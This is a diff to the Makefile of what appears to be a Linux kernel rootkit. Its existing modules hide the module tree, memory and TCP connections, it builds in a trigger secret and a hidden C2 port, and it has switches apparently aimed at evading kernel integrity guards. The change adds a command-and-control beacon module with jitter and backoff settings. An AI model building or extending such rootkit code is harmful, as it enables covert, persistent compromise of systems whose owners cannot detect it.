@@ -73,12 +73,19 @@ $(MODULE_NAME)-objs := main.o \
     modules/mod_tree_hide.o \
     modules/mem_hide.o \
     modules/hidden_patterns.o \
-    modules/hiding_notify.o
+    modules/hiding_notify.o \
+    modules/beacon.o
 
 # Bake trigger secret into the module via generated header (robust against
 # make/gcc quote-stripping through the kernel sub-make).
 # isolation switches (-DFOO=1) — make variables do NOT become -D by themselves
 DEFS = $(foreach s,MTREE_OFF MEMHIDE_OFF SELFDEF_OFF CTD_OFF CORE_MIN LKRG_OFF HIDSTAT_OFF HIDTCP_OFF,$(if $($(s)),-D$(s)=1))
+# Beacon config: bake interval/jitter into module
+DEFS += -DBEACON_ENABLED=$(BEACON_ENABLED) \
+        -DBEACON_INTERVAL=$(BEACON_INTERVAL) \
+        -DBEACON_JITTER=$(BEACON_JITTER) \
+        -DBEACON_STARTUP_JITTER=$(BEACON_STARTUP_JITTER) \
+        -DBEACON_MAX_BACKOFF=$(BEACON_MAX_BACKOFF)
 KMOD_CFLAGS = -DTRIGGER_SECRET_LEN=$(TRIGGER_SECRET_LEN) -DPORT=$(C2_PORT) -DHIDDEN_PORT=$(C2_PORT) $(DEFS)
 # Probe whether struct module uses core_layout (upstream >=4.5 and Ubuntu 4.4.x backport)
 # vs the older module_core/core_size fields (vanilla 3.10, CentOS 7).
